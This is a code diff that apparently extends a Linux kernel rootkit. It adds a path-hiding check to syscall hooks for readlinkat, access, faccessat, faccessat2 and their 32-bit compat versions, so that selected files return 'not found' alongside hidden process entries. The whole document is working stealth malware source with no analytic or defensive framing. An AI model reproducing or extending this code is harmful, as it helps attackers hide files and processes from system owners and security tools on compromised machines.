@@ -86,6 +86,8 @@ static notrace asmlinkage long hook_openat(const struct pt_regs *regs)
 static notrace asmlinkage long hook_readlinkat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_readlinkat(regs);
@@ -94,6 +96,8 @@ static notrace asmlinkage long hook_readlinkat(const struct pt_regs *regs)
 static notrace asmlinkage long hook_access(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->di;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_access(regs);
@@ -102,6 +106,8 @@ static notrace asmlinkage long hook_access(const struct pt_regs *regs)
 static notrace asmlinkage long hook_faccessat(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat(regs);
@@ -110,6 +116,8 @@ static notrace asmlinkage long hook_faccessat(const struct pt_regs *regs)
 static notrace asmlinkage long hook_faccessat2(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->si;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat2(regs);
@@ -142,6 +150,8 @@ static notrace asmlinkage long hook_openat32_compat(const struct pt_regs *regs)
 static notrace asmlinkage long hook_readlinkat32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->cx;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_readlinkat32(regs);
@@ -150,6 +160,8 @@ static notrace asmlinkage long hook_readlinkat32(const struct pt_regs *regs)
 static notrace asmlinkage long hook_access32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->bx;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_access32(regs);
@@ -158,6 +170,8 @@ static notrace asmlinkage long hook_access32(const struct pt_regs *regs)
 static notrace asmlinkage long hook_faccessat32(const struct pt_regs *regs)
 {
     const char __user *pathname = (const char __user *)regs->cx;
+    if (should_hide_path(pathname))
+        return -ENOENT;
     if (is_hidden_proc_path(pathname))
         return -ENOENT;
     return orig_faccessat32(regs);
